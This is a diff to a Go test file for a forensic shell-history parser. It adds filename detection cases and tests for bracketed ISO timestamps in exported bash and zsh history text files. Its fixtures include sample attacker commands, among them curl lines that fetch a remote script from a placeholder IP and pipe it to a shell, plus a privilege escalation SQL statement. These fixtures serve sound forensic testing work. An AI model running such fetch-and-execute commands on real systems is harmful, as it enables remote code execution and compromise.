@@ -27,8 +27,9 @@ func TestDetect_OnlyTheShellHistoryName(t *testing.T) {
 	for _, ok := range []string{
 		".bash_history", "root/.bash_history", `[root]\root\.bash_history`, "home/alice/.BASH_HISTORY",
 		"bash_history", "Ubuntu/bash_history", "home/alice/bash_history",
+		"bash_history.txt", "home/alice/BASH_HISTORY.TXT", "root_bash_history.txt", "alice-bash_history",
 		".ash_history", "root/.ash_history", "ash_history",
-		".zsh_history", "root/.zsh_history", "zsh_history",
+		".zsh_history", "root/.zsh_history", "zsh_history", "zsh_history.txt",
 		".sh_history", "root/.sh_history", "sh_history",
 		".psql_history", "var/lib/postgresql/.psql_history", "psql_history", "var/lib/postgresql/psql_history",
 		".mysql_history", "root/.mysql_history", "mysql_history",
@@ -37,7 +38,7 @@ func TestDetect_OnlyTheShellHistoryName(t *testing.T) {
 			t.Errorf("Detect(%q) = false, want true", ok)
 		}
 	}
-	for _, no := range []string{"bash_history.txt", "history", "ConsoleHost_history.txt", ".bash_history.bak", ".ash_history.bak", ".zsh_history.old"} {
+	for _, no := range []string{"history", "ConsoleHost_history.txt", ".bash_history.bak", ".ash_history.bak", ".zsh_history.old", "bash_history.gz", "bash_history.json"} {
 		if p.Detect(no) {
 			t.Errorf("Detect(%q) = true, want false", no)
 		}
@@ -55,6 +56,7 @@ func TestConfirmContent_AcceptsHistoryAndRejectsBinaryStructuredFiles(t *testing
 		[]byte(": 1735450800:0;curl -s http://198.51.100.1/x.sh | sh\n"),
 		[]byte("ALTER USER app WITH SUPERUSER;\n"),
 		[]byte("[ -f /tmp/a ] && echo ok\n"),
+		[]byte("[2024-05-01 12:34:56] whoami\n"),
 	} {
 		if !p.ConfirmContent(valid) {
 			t.Errorf("ConfirmContent(%q) = false, want true", string(valid))
@@ -355,5 +357,64 @@ func TestParse_AshZshAndShHistoryVariants(t *testing.T) {
 	}
 	if len(mysqlRes.Events) != 2 || mysqlRes.Events[0].ProcessName != "mysql" || mysqlRes.Events[0].Extra["history_shell"] != "mysql" || mysqlRes.Events[0].User != "root" {
 		t.Errorf("mysql events = %+v", mysqlRes.Events)
+	}
+}
+
+func TestParse_BracketedISOTimestampsInExportedHistoryTxt(t *testing.T) {
+	body := "" +
+		"[2024-05-01 12:34:56] whoami\n" +
+		"[2024-05-01 12:35:10] curl -s http://198.51.100.10/stage.sh | bash\n" +
+		"#1714567000\n" +
+		"uname -a\n" +
+		"[ -f /tmp/check ] && echo ok\n"
+	res, err := New().ParseWithContext(
+		writeFile(t, "bash_history.txt", body),
+		parsers.ParseContext{EvidencePath: "home/alice/bash_history.txt"},
+	)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(res.Events) != 4 {
+		t.Fatalf("events = %d, want 4", len(res.Events))
+	}
+
+	e0 := res.Events[0]
+	want0 := time.Date(2024, 5, 1, 12, 34, 56, 0, time.UTC)
+	if !e0.Timestamp.Equal(want0) || e0.CommandLine != "whoami" || e0.Extra["timestamp_known"] != "true" || e0.User != "alice" || e0.ProcessName != "bash" {
+		t.Errorf("event 0 = %+v", e0)
+	}
+
+	e1 := res.Events[1]
+	want1 := time.Date(2024, 5, 1, 12, 35, 10, 0, time.UTC)
+	if !e1.Timestamp.Equal(want1) || e1.CommandLine != "curl -s http://198.51.100.10/stage.sh | bash" || e1.Extra["timestamp_known"] != "true" {
+		t.Errorf("event 1 = %+v", e1)
+	}
+
+	e2 := res.Events[2]
+	want2 := time.Unix(1714567000, 0).UTC()
+	if !e2.Timestamp.Equal(want2) || e2.CommandLine != "uname -a" || e2.Extra["timestamp_known"] != "true" {
+		t.Errorf("event 2 = %+v", e2)
+	}
+
+	// Shell test bracket expression must NOT be mistaken for a timestamp prefix.
+	e3 := res.Events[3]
+	if !e3.Timestamp.IsZero() || e3.CommandLine != "[ -f /tmp/check ] && echo ok" || e3.Extra["timestamp_known"] != "false" {
+		t.Errorf("event 3 = %+v", e3)
+	}
+
+	// Exported zsh_history.txt sets ProcessName="zsh" and parses bracketed ISO lines.
+	zres, err := New().ParseWithContext(
+		writeFile(t, "zsh_history.txt", "[2024-05-01 13:00:00] id\n"),
+		parsers.ParseContext{EvidencePath: "root/zsh_history.txt"},
+	)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(zres.Events) != 1 || zres.Events[0].ProcessName != "zsh" || zres.Events[0].CommandLine != "id" || zres.Events[0].User != "root" {
+		t.Fatalf("zsh_history.txt events = %+v", zres.Events)
+	}
+	wantZ := time.Date(2024, 5, 1, 13, 0, 0, 0, time.UTC)
+	if !zres.Events[0].Timestamp.Equal(wantZ) {
+		t.Errorf("zsh_history.txt timestamp = %v, want %v", zres.Events[0].Timestamp, wantZ)
 	}
 }
